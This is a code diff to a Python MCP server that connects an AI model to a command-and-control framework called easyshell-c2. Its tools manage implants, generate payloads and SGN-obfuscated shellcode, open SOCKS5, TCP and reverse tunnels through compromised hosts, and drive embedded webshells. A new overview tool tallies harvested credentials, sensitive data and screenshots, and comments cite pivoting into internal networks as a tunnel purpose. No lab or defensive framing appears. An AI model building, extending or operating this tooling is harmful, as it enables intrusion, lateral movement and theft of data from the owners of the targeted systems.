@@ -24,17 +24,21 @@ import socket
 import subprocess
 import time
 from pathlib import Path
-from typing import Optional
+from typing import Any, Optional
 
 import httpx
 from mcp.server.fastmcp import FastMCP
 
 from easyshell_api import EasyShellAPI, client_from_env
+from webshell_api import WebShellAPI
+from webshell_api import client_from_env as webshell_client_from_env
+from webshell_tools import register_webshell_tools
 
 mcp = FastMCP("easyshell-c2", log_level="INFO")
 logger = logging.getLogger("easyshell-mcp")
 
 _api: Optional[EasyShellAPI] = None
+_ws_api: Optional[WebShellAPI] = None
 _tunnels: dict[str, dict] = {}
 
 
@@ -43,6 +47,19 @@ def _get_api() -> EasyShellAPI:
     if _api is None:
         _api = client_from_env()
     return _api
+
+
+def _get_ws_api() -> WebShellAPI:
+    """WebShell RPC 客户端（原 MoreLian 能力）。
+
+    与 `_get_api()` 共用同一套 base_url + JWT + Session 语义：`auth=_get_api()` 让
+    WebShell RPC 复用 EasyShell 的登录态，token 过期时由宿主那层自动重登一次。
+    这意味着 MCP 只需要一份配置、一次登录，没有第二条认证链路。
+    """
+    global _ws_api
+    if _ws_api is None:
+        _ws_api = webshell_client_from_env(auth=_get_api())
+    return _ws_api
 
 
 def _ok(resp: dict) -> bool:
@@ -99,6 +116,24 @@ def _format_route_hint(route_data: dict) -> str:
         return "路由: 单跳"
     suffix = f" ({hops} 跳)" if hops > 1 else ""
     return f"路由: {chain}{suffix}"
+
+
+def _tunnel_remark(purpose: str) -> dict:
+    """隧道用途 → 请求体字段。
+
+    控制台隧道表要显示「用途/备注」，后端 `POST /socks5/start` 同时认 `Remark`（新键）
+    与 `Purpose`（别名）；这里两个都发，避免不同版本后端只认其中一个。
+    留空时不发这两个键（由服务端补默认说明）。
+    """
+    text = (purpose or "").strip()
+    if not text:
+        return {}
+    return {"Remark": text, "Purpose": text}
+
+
+def _tunnel_purpose_line(purpose: str) -> str:
+    text = (purpose or "").strip()
+    return f"  用途: {text}" if text else "  用途: （未填写，由服务端补默认说明）"
 
 
 def _format_upload_job(u: dict) -> str:
@@ -247,6 +282,68 @@ async def easyshell_server_info() -> str:
         f"  UPX 嵌入: {rt.get('upx_embedded', '?')}",
         f"  SGN 可用: {rt.get('sgn_available', '?')}",
     ]
+    return "\n".join(lines)
+
+
+@mcp.tool()
+async def project_overview(include_webshell: bool = True) -> str:
+    """项目全景：一次调用拿到植入体 / 隧道 / 凭据 / 敏感信息 / 监听器 / WebShell 目标计数 + 下一步工具建议。
+
+    为什么要这个工具：AI 开局通常要连发 5~8 个工具（list_clients / list_tunnels /
+    list_credentials / list_sensitive / list_listeners / webshell_list_targets …）才拼出
+    「现在手上有什么资产」。服务端把上面这些压成一次 `GET /mcp/project`：计数在宿主进程内
+    聚合（WebShell 走进程内调用），所以**本工具只发一次 HTTP，也不再额外打 WebShell RPC**。
+    先看全景、再按 hints 钻取细节，能显著减少模型往返与 token 消耗（对齐 Yakit 项目库的资产视图）。
+
+    Args:
+        include_webshell: True（默认）=显示 WebShell 目标/分组计数；False=只看 EasyShell 侧资产
+            计数
+
+    Returns:
+        各资产计数、WebShell 引擎状态、下一步建议工具（hints）。
+    """
+    api = _get_api()
+    try:
+        resp = await api.get("mcp/project")
+    except Exception as e:  # noqa: BLE001 - 连接失败要给模型看得懂的文案
+        return f"查询失败 {api.base_url}: {e}"
+    # 后端同时给 code 与 status（都是 200），两个都认，避免中间层改动导致误判失败。
+    if not (_ok(resp) or resp.get("code") == 200):
+        return f"查询失败: {_err(resp)}"
+
+    data = resp.get("data") or {}
+    counts = data.get("counts") or {}
+    engine = data.get("engine") or {}
+    hints = data.get("hints") or []
+
+    rows = [
+        ("植入体总数", counts.get("clientsTotal", 0)),
+        ("植入体在线", counts.get("clientsOnline", 0)),
+        ("隧道总数", counts.get("tunnels", 0)),
+        ("隧道运行中", counts.get("tunnelsRunning", 0)),
+        ("凭据", counts.get("credentials", 0)),
+        ("敏感信息", counts.get("sensitive", 0)),
+        ("截屏", counts.get("screenshots", 0)),
+        ("监听器", counts.get("listeners", 0)),
+    ]
+    if include_webshell:
+        rows += [
+            ("WebShell 目标", counts.get("webshells", 0)),
+            ("WebShell 分组", counts.get("webshellGroups", 0)),
+        ]
+
+    lines = ["项目全景", "-" * 34]
+    for name, value in rows:
+        lines.append("  %-12s %s" % (name, value))
+    lines.append(
+        "  WebShell 引擎  %s" % ("就绪" if engine.get("ready") else "未就绪")
+        + (f"（{engine.get('error')}）" if engine.get("error") else "")
+    )
+
+    shown = [h for h in hints if include_webshell or "WebShell" not in str(h)]
+    if shown:
+        lines.append("下一步:")
+        lines += [f"  - {h}" for h in shown]
     return "\n".join(lines)
 
 
@@ -481,6 +578,7 @@ async def easyshell_start_socks5(
     password: str = "",
     force: bool = True,
     group_key: str = "",
+    purpose: str = "",
 ) -> str:
     """为植入体创建 SOCKS5 隧道（端口开在 TeamServer 上，流量从植入体出口）。
 
@@ -491,6 +589,8 @@ async def easyshell_start_socks5(
         password: SOCKS5 密码（可空）
         force: True 时若同 uid 已有隧道则先关闭再建
         group_key: 负载组键；同端口多 implant 填相同值可轮询分担（参考 frp group）
+        purpose: 这条隧道的用途，会显示在控制台隧道表里（如「打 10.0.0.0/24 内网」）；
+            不填会由服务端补默认说明
     """
     api = _get_api()
     uid = await _resolve_uid(api, uid.strip())
@@ -522,17 +622,24 @@ async def easyshell_start_socks5(
         "Password": password,
         "Type": "socks5",
         "GroupKey": group_key.strip(),
+        **_tunnel_remark(purpose),
     })
     if not _ok(resp):
         return f"建隧道失败: {_err(resp)}"
 
     route_hint = _format_route_hint(await _fetch_tunnel_route(api, uid))
-    _tunnels[str(port)] = {"uid": uid, "port": port, "created_at": time.time(), "group_key": group_key.strip()}
+    _tunnels[str(port)] = {
+        "uid": uid, "port": port, "created_at": time.time(),
+        "group_key": group_key.strip(), "purpose": purpose.strip(),
+    }
     auth = ""
     if username:
         auth = f" --proxy-user {username}:{password}"
     gk = f" group={group_key}" if group_key.strip() else ""
-    return f"SOCKS5 就绪: curl --socks5 127.0.0.1:{port}{auth} http://目标/{gk}\n{route_hint}"
+    return (
+        f"SOCKS5 就绪: curl --socks5 127.0.0.1:{port}{auth} http://目标/{gk}\n"
+        f"{_tunnel_purpose_line(purpose)}\n{route_hint}"
+    )
 
 
 @mcp.tool()
@@ -542,6 +649,7 @@ async def easyshell_start_stcp_tunnel(
     target_addr: str,
     secret_key: str,
     force: bool = True,
+    purpose: str = "",
 ) -> str:
     """创建 STCP 密钥隧道（TeamServer visitor 端口 + 植入体侧 tcp 转发，植入体无额外协议）。
 
@@ -553,6 +661,7 @@ async def easyshell_start_stcp_tunnel(
         target_addr: 植入体可达的内网目标 host:port
         secret_key: STCP 密钥（至少 8 位）
         force: 同 uid 已有隧道时先关闭
+        purpose: 这条隧道的用途，会显示在控制台隧道表里；不填会由服务端补默认说明
     """
     api = _get_api()
     uid = uid.strip()
@@ -578,9 +687,13 @@ async def easyshell_start_stcp_tunnel(
         "Type": "forward",
         "TargetAddr": target_addr.strip(),
         "Sk": secret_key.strip(),
+        **_tunnel_remark(purpose),
     })
     if _ok(resp):
-        return f"STCP 就绪: visitor 连 TeamServer:{local_port}，首包 SHA256(sk) 32B，转发→ {target_addr}"
+        return (
+            f"STCP 就绪: visitor 连 TeamServer:{local_port}，首包 SHA256(sk) 32B，转发→ {target_addr}\n"
+            f"{_tunnel_purpose_line(purpose)}"
+        )
     return f"失败: {_err(resp)}"
 
 
@@ -591,6 +704,7 @@ async def easyshell_start_http_tunnel(
     target_addr: str = "",
     username: str = "",
     password: str = "",
+    purpose: str = "",
 ) -> str:
     """创建 HTTP 隧道（仅 TeamServer 解析 HTTP；植入体仍走既有 tcp/socks5 转发）。
 
@@ -600,6 +714,7 @@ async def easyshell_start_http_tunnel(
         target_addr: 反向模式填内网 Web host:port；留空=HTTP CONNECT 正向代理
         username: CONNECT/SOCKS 认证（可空）
         password: 密码（可空）
+        purpose: 这条隧道的用途，会显示在控制台隧道表里；不填会由服务端补默认说明
     """
     api = _get_api()
     if local_port <= 0:
@@ -614,13 +729,20 @@ async def easyshell_start_http_tunnel(
         "Password": password,
         "Type": "http",
         "TargetAddr": target_addr.strip(),
+        **_tunnel_remark(purpose),
     }
     resp = await api.post("socks5/start", json_body=body)
     if _ok(resp):
         if target_addr.strip():
-            return f"HTTP 反向代理: TeamServer:{local_port} → {target_addr}（经植入体）"
+            return (
+                f"HTTP 反向代理: TeamServer:{local_port} → {target_addr}（经植入体）\n"
+                f"{_tunnel_purpose_line(purpose)}"
+            )
         auth = f" user={username}" if username else ""
-        return f"HTTP CONNECT 代理: 配置 HTTP 代理 127.0.0.1:{local_port}{auth}"
+        return (
+            f"HTTP CONNECT 代理: 配置 HTTP 代理 127.0.0.1:{local_port}{auth}\n"
+            f"{_tunnel_purpose_line(purpose)}"
+        )
     return f"失败: {_err(resp)}"
 
 
@@ -1884,6 +2006,7 @@ async def easyshell_gen_payload(
     pass_phrase: str = "",
     implant_lang: str = "rust",
     legacy_upx: bool = False,
+    remark: str = "MCP 生成载荷",
 ) -> str:
     """生成植入体 PE/ELF 并保存到本机（对应 Web /Server 客户端生成）。
 
@@ -1895,6 +2018,7 @@ async def easyshell_gen_payload(
         pass_phrase: 植入体连接密码（可选）
         implant_lang: rust | go（go 仅 windows）
         legacy_upx: 是否 UPX 压缩
+        remark: 签发备注（必填，<=128 字符；写进「已签发」台账，默认「MCP 生成载荷」）
     """
     api = _get_api()
     body = {
@@ -1904,6 +2028,7 @@ async def easyshell_gen_payload(
         "pass": pass_phrase,
         "implantLang": implant_lang.strip() or "rust",
         "legacyUpx": legacy_upx,
+        "remark": (remark.strip() or "MCP 生成载荷")[:128],
     }
     try:
         data = await api.download_binary("client/GenServer", json_body=body, timeout=300)
@@ -1925,6 +2050,7 @@ async def easyshell_gen_shellcode(
     arch_type: str = "amd64",
     pass_phrase: str = "",
     use_sgn: bool = False,
+    remark: str = "MCP 生成 shellcode",
 ) -> str:
     """生成 stageless shellcode 并保存到本机。
 
@@ -1935,6 +2061,7 @@ async def easyshell_gen_shellcode(
         arch_type: amd64 | 386
         pass_phrase: 连接密码
         use_sgn: 是否 SGN 混淆
+        remark: 签发备注（必填，<=128 字符，与服务端台账一致）
     """
     api = _get_api()
     body = {
@@ -1944,6 +2071,7 @@ async def easyshell_gen_shellcode(
         "pass": pass_phrase,
         "format": "bin",
         "sgn": use_sgn,
+        "remark": (remark.strip() or "MCP 生成 shellcode")[:128],
     }
     try:
         data = await api.download_binary("shellcode/stageless", json_body=body, timeout=300)
@@ -2663,7 +2791,13 @@ async def easyshell_batch_exec(
 
 
 @mcp.tool()
-async def easyshell_start_tcp_tunnel(uid: str, local_port: int, target_addr: str, group_key: str = "") -> str:
+async def easyshell_start_tcp_tunnel(
+    uid: str,
+    local_port: int,
+    target_addr: str,
+    group_key: str = "",
+    purpose: str = "",
+) -> str:
     """创建 TCP 端口转发隧道（TeamServer 本地端口 → 植入体侧目标）。
 
     Args:
@@ -2671,6 +2805,7 @@ async def easyshell_start_tcp_tunnel(uid: str, local_port: int, target_addr: str
         local_port: TeamServer 监听端口，0=自动
         target_addr: 植入体可达的目标 host:port
         group_key: 负载组键；同端口多 implant 轮询（TCP 组内 target 须一致）
+        purpose: 这条隧道的用途，会显示在控制台隧道表里；不填会由服务端补默认说明
     """
     api = _get_api()
     uid = await _resolve_uid(api, uid.strip())
@@ -2687,15 +2822,19 @@ async def easyshell_start_tcp_tunnel(uid: str, local_port: int, target_addr: str
         "Type": "forward",
         "TargetAddr": target_addr.strip(),
         "GroupKey": group_key.strip(),
+        **_tunnel_remark(purpose),
     })
     if _ok(resp):
         route_hint = _format_route_hint(await _fetch_tunnel_route(api, uid))
         _tunnels[str(local_port)] = {
             "uid": uid, "port": local_port, "type": "forward", "target": target_addr,
-            "group_key": group_key.strip(),
+            "group_key": group_key.strip(), "purpose": purpose.strip(),
         }
         gk = f" group={group_key}" if group_key.strip() else ""
-        return f"正向转发就绪: 127.0.0.1:{local_port} → {target_addr}（出口 {uid[:10]}…）{gk}\n{route_hint}"
+        return (
+            f"正向转发就绪: 127.0.0.1:{local_port} → {target_addr}（出口 {uid[:10]}…）{gk}\n"
+            f"{_tunnel_purpose_line(purpose)}\n{route_hint}"
+        )
     return f"失败: {_err(resp)}"
 
 
@@ -2758,6 +2897,7 @@ async def easyshell_start_backward_tunnel(
     local_addr: str,
     mirror_port: int = 0,
     force: bool = True,
+    purpose: str = "",
 ) -> str:
     """创建反向映射隧道（植入体监听 → TeamServer LocalAddr 桥接）。
 
@@ -2769,6 +2909,7 @@ async def easyshell_start_backward_tunnel(
         local_addr: TeamServer 桥接目标，如 127.0.0.1:7000
         mirror_port: TeamServer 可选镜像端口，0=不镜像
         force: 同 uid 已有隧道时先关闭
+        purpose: 这条隧道的用途，会显示在控制台隧道表里；不填会由服务端补默认说明
     """
     api = _get_api()
     uid = await _resolve_uid(api, uid.strip())
@@ -2789,6 +2930,7 @@ async def easyshell_start_backward_tunnel(
         "Type": "backward",
         "TargetAddr": listen_addr.strip(),
         "LocalAddr": local_addr.strip(),
+        **_tunnel_remark(purpose),
     }
     resp = await api.post("socks5/start", json_body=body)
     if not _ok(resp):
@@ -2799,8 +2941,162 @@ async def easyshell_start_backward_tunnel(
         f"反向映射就绪:\n"
         f"  植入体监听: {listen_addr}\n"
         f"  TeamServer 桥接: {local_addr}{mirror}\n"
+        f"{_tunnel_purpose_line(purpose)}\n"
         f"{route_hint}"
     )
+
+
+# ============================================================
+# 网站隧道（WebShell 侧中继）— 走宿主 REST，不经 webshell RPC
+#   主机隧道 = 植入体侧 socks5/forward（easyshell_* 那套）
+#   网站隧道 = 内嵌 WebShell 引擎在控制台开的中继端口，出口是 WebShell 目标
+# ============================================================
+
+
+def _site_tunnel_rows(data: Any) -> list[dict]:
+    """`GET /tunnel/site` 的 data 可能是 list 或 {list:[...]/total}，两种都认。"""
+    if isinstance(data, list):
+        return [x for x in data if isinstance(x, dict)]
+    if isinstance(data, dict):
+        for key in ("list", "items", "rows", "tunnels"):
+            rows = data.get(key)
+            if isinstance(rows, list):
+                return [x for x in rows if isinstance(x, dict)]
+    return []
+
+
+@mcp.tool()
+async def site_tunnel_list(keyword: str = "", status: str = "") -> str:
+    """列出「网站隧道」（WebShell 侧中继，`GET /tunnel/site`）。
+
+    网站隧道与主机隧道的区别：主机隧道出口是植入体（socks5/forward），网站隧道出口是
+    WebShell 目标，端口开在控制台本机。两者都带「用途/备注」，控制台隧道表可按用途区分。
+
+    Args:
+        keyword: 关键字过滤（目标/用途/监听地址，留空=全部）
+        status: 状态过滤（如 running / stopped，留空=全部）
+
+    Returns:
+        隧道列表：id / 类型 / WebShell 目标 / 监听 / 状态 / 用途。
+    """
+    api = _get_api()
+    params: dict[str, Any] = {}
+    if keyword.strip():
+        params["keyword"] = keyword.strip()
+    if status.strip():
+        params["status"] = status.strip()
+    try:
+        resp = await api.get("tunnel/site", params=params or None)
+    except Exception as e:  # noqa: BLE001
+        return f"查询失败 {api.base_url}: {e}"
+    if not _ok(resp):
+        return f"查询失败: {_err(resp)}"
+
+    rows = _site_tunnel_rows(resp.get("data"))
+    if not rows:
+        return f"没有网站隧道（keyword={keyword or '全部'}, status={status or '全部'}）"
+    lines = ["网站隧道 %d 条" % len(rows), "id | 类型 | WebShell目标 | 监听 | 状态 | 用途", "-" * 96]
+    for row in rows:
+        tid = row.get("id") or row.get("ID") or "?"
+        mode = row.get("mode") or row.get("Mode") or "?"
+        shell = row.get("shellId") or row.get("ShellId") or row.get("shellID") or "?"
+        host = row.get("bindHost") or row.get("BindHost") or "127.0.0.1"
+        port = row.get("bindPort") or row.get("BindPort") or 0
+        state = row.get("status") or row.get("Status") or "?"
+        remark = str(row.get("remark") or row.get("Remark") or row.get("purpose") or "").strip() or "未填写"
+        lines.append("  %-10s | %-8s | %-14s | %s:%s | %-8s | %s" % (
+            str(tid)[:10], str(mode)[:8], str(shell)[:14], host, port, str(state)[:8], remark,
+        ))
+    return _truncate("\n".join(lines))
+
+
+@mcp.tool()
+async def site_tunnel_start(
+    shell_id: str,
+    mode: str = "socks5",
+    bind_host: str = "127.0.0.1",
+    bind_port: int = 0,
+    target: str = "",
+    purpose: str = "",
+) -> str:
+    """创建网站隧道（`POST /tunnel/site/start`，出口是 WebShell 目标）。
+
+    Args:
+        shell_id: WebShell 目标 id（webshell_list_targets 的「目标id」）
+        mode: socks5 | http（中继协议）
+        bind_host: 控制台侧监听地址，默认 127.0.0.1
+        bind_port: 控制台侧监听端口，0=服务端分配
+        target: 可选：仅放行/指向的内网目标 host:port（留空=按 mode 默认语义）
+        purpose: **必填**——这条隧道的用途，会显示在控制台隧道表里（如「打内网 OA」）。
+            为空视为参数错误，直接本地拒绝，不向后端发请求
+
+    Returns:
+        隧道 id、监听地址与用途回显。
+    """
+    if not (purpose or "").strip():
+        raise ValueError("参数错误：purpose（隧道用途/备注）不能为空 —— 控制台隧道表要靠它区分用途")
+    if not (shell_id or "").strip():
+        raise ValueError("参数错误：shell_id 不能为空（先 webshell_list_targets 取目标 id）")
+
+    body: dict[str, Any] = {
+        "shellId": shell_id.strip(),
+        "mode": (mode or "socks5").strip(),
+        "bindHost": (bind_host or "127.0.0.1").strip(),
+        "bindPort": int(bind_port or 0),
+        "remark": purpose.strip(),
+    }
+    if (target or "").strip():
+        body["target"] = target.strip()
+
+    api = _get_api()
+    try:
+        resp = await api.post("tunnel/site/start", json_body=body)
+    except Exception as e:  # noqa: BLE001
+        return f"创建失败 {api.base_url}: {e}"
+    if not _ok(resp):
+        return f"创建失败: {_err(resp)}"
+
+    data = resp.get("data") if isinstance(resp.get("data"), dict) else {}
+    tid = data.get("id") or data.get("ID") or "?"
+    listen = data.get("listenAddr") or f"{body['bindHost']}:{data.get('bindPort') or body['bindPort']}"
+    return (
+        f"网站隧道已创建\n"
+        f"  id: {tid}\n  模式: {body['mode']}\n  监听: {listen}\n"
+        f"  目标: {body['shellId']}" + (f"\n  放行: {body['target']}" if "target" in body else "") + "\n"
+        f"  用途: {purpose.strip()}\n"
+        f"  停止: site_tunnel_stop('{tid}')"
+    )
+
+
+@mcp.tool()
+async def site_tunnel_stop(tunnel_id: str) -> str:
+    """停止网站隧道（`POST /tunnel/site/stop`，body `{id}`）。
+
+    Args:
+        tunnel_id: 网站隧道 id（site_tunnel_list 里的 id）
+
+    Returns:
+        停止结果（失败时带后端 error 原文，隧道可保留在表里重试）。
+    """
+    key = (tunnel_id or "").strip()
+    if not key:
+        raise ValueError("参数错误：tunnel_id 不能为空（先 site_tunnel_list 取 id）")
+    api = _get_api()
+    try:
+        resp = await api.post("tunnel/site/stop", json_body={"id": key})
+    except Exception as e:  # noqa: BLE001
+        return f"停止失败 {api.base_url}: {e}"
+    if not _ok(resp):
+        return f"停止失败: {_err(resp)}"
+    return f"已停止网站隧道 {key}（隧道记录仍在表里，可用 DELETE /tunnel/site 删除）"
+
+
+# ============================================================
+# WebShell 工具族（原 MoreLian 能力，内嵌引擎，走同一 host 的 RPC 端点）
+#   webshell_* 精选工具 + webshell_rpc 逃生口；
+#   注册在 easyshell_* 之后，命名不与既有工具冲突（skill 文档引用的 easyshell_* 不变）。
+# ============================================================
+register_webshell_tools(mcp, api_factory=_get_ws_api)
 
 
 if __name__ == "__main__":
